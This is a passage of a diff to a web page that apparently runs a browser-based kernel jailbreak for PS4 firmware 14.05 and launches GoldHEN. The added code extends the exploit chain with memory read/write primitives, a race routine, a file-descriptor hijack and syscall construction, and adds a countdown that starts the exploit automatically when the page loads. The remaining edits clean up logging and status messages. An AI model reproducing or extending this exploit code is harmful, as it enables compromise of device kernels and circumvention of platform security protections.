+                  var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
+                  for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
                   var doRace=async function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
@@ -1190,7 +1226,7 @@ function run(){
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGM,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1279,8 +1315,6 @@ function run(){
                     var acCanRetry=false, acAtt=0;
                     try{ acAtt=parseInt(sessionStorage.getItem("x1408s_try")||"0",10)||0; acCanRetry=true; }catch(e){}
                     var qBig=function(x){ return (typeof x==="bigint")?x:BigInt(x||0); };
-                    plog("X1408S-RACE","rvHold=0x"+qBig(rf.rvHold).toString(16)+" rvHold2=0x"+qBig(rf.rvHold2).toString(16)+" rvDel=0x"+qBig(rf.rvDel).toString(16)+" rvDel2=0x"+qBig(rf.rvDel2).toString(16)+" rvCre=0x"+qBig(rf.rvCre).toString(16)+" rvCre2=0x"+qBig(rf.rvCre2).toString(16)+" a8=0x"+qBig(rf.a8).toString(16)+" a10=0x"+qBig(rf.a10).toString(16));
-                    plog("X1408S-RACE-T","dtC="+rf.dtC+" holdMs="+rf.holdMs+" w2Ms="+rf.w2Ms+" evH="+rf.evH+" w2to="+(rf.w2to?1:0)+" hto="+(rf.hto?1:0));
                     var qDoSysCode=function(code,num,a0,a1,a2,a3,a4){
                       var off=SYSOFF[num]; if(off===undefined) return "NOOFF";
                       var stub=mp+BigInt(off);
@@ -1334,7 +1368,6 @@ function run(){
                     RW.write64(qOutL,4n); RW.write64(qOutV,0n);
                     qDoSys(118,3n,0xffffn,0x1008n,qOutV,qOutL);
                     var qgs=RW.read64(SCR), qgv=RW.read32(qOutV)>>>0, qgl=RW.read32(qOutL)>>>0;
-                    plog("X1408S-QCHK","mode="+qMode+" gs=0x"+qgs.toString(16)+" gv=0x"+qgv.toString(16)+" gl="+qgl);
                     ;
                     if(qgs===0n && (qgv&0xffff)===0x5678){
                       ;
@@ -1943,16 +1976,20 @@ document.getElementById("b").onclick=__go;
   var logEl = document.getElementById("log");
   var stEl = document.getElementById("hdr-st");
   var uaEl = document.getElementById("UA");
-  var lines = [];
   var LOGMAX = 400;
-  var origPlog = window.plog;
   var origGo = window.__go;
   var finished = false;
+  var lastStText = "";
+  var lastStCls = "";
 
   function setSt(text, cls) {
     if (!stEl) return;
+    var c = cls || "";
+    if (text === lastStText && c === lastStCls) return;
+    lastStText = text;
+    lastStCls = c;
     stEl.textContent = text;
-    stEl.className = cls || "";
+    stEl.className = c;
   }
   function classFor(text) {
     if (/FAIL|ERROR|THREW|MISMATCH|WRONG|MISSING|TIMEOUT|ABORT|NOMATCH|MISS\b|SKIP|NOWIN/i.test(text)) return "bad";
@@ -1961,8 +1998,6 @@ document.getElementById("b").onclick=__go;
     return "";
   }
   function addLine(text, forceCls) {
-    lines.push(text);
-    if (lines.length > LOGMAX) lines.shift();
     if (!logEl) return;
     var row = document.createElement("div");
     row.textContent = text;
@@ -1977,18 +2012,15 @@ document.getElementById("b").onclick=__go;
     finished = true;
     try { sessionStorage.setItem("fj_jb_done", "1"); } catch (e) {}
     setSt("Jailbroken ✔", "ok");
-    document.body.className = "done";
     addLine("KEX  GoldHEN launched", "ok");
   }
   function finishFail(label) {
     if (finished) return;
     finished = true;
     setSt(label || "Jailbreak failed - refresh and try again", "bad");
-    document.body.className = "fail";
   }
 
   window.plog = function (tag, detail) {
-    try { if (origPlog) origPlog(tag, detail); } catch (e) {}
     var t = String(tag || "");
     var text = t + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
@@ -2027,7 +2059,7 @@ document.getElementById("b").onclick=__go;
   var already = false;
   try { already = sessionStorage.getItem("fj_jb_done") === "1"; } catch (e) {}
 
-  addLine("FATJASUN  //  PS4 14.05  //  GoldHEN v2.4b19.3", "dim");
+  addLine("EXLPO  //  PS4 14.05  //  GoldHEN v2.4b19.3", "dim");
   addLine("KEX  app " + (fwKey ? ("PS4 " + fwKey) : uaStr || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
 
   window.addEventListener("error", function (e) {
@@ -2041,13 +2073,21 @@ document.getElementById("b").onclick=__go;
     setSt("Already jailbroken this session.", "ok");
     addLine("Already jailbroken this session.", "ok");
   } else {
-    setSt("Starting in 1s...", "run");
-    setTimeout(function () {
-      setSt("Preparing...", "run");
-      if (typeof origGo === "function") origGo();
+    var cd = 3;
+    setSt("Starting in " + cd + "s...", "run");
+    var cdTimer = setInterval(function () {
+      cd--;
+      if (cd > 0) {
+        setSt("Starting in " + cd + "s...", "run");
+      } else {
+        clearInterval(cdTimer);
+        setSt("Preparing...", "run");
+        if (typeof origGo === "function") origGo();
+      }
     }, 1000);
   }
 })();
 </script>
 </body>
 </html>
+ 
